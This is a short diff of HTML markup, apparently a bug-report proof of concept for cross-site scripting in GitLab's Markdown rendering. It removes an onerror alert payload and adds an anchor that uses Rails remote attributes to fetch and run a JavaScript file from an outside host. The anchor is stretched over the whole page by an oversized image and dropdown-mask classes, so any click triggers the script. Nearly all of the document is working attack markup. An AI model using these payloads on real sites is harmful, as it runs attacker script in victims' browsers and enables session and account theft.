@@ -1,3 +1,10 @@
-<div class="md md-file">
-&#x000A;<p><a href="b" rel="nofollow"> <form class="gl-show-field-errors"> <input type="text" title='&lt;img src=x onerror="alert(document.domain)"&gt;'> </form></a></p>
-</div>
+</p>
+<a 
+  data-remote="true"
+  data-method="get"
+  data-type="script"
+  href="https://gitlab.com/wbowling/wiki/raw/master/test.js"
+  class='atwho-view select2-drop-mask pika-select'
+>
+  <img height=10000 width=10000>
+</a>
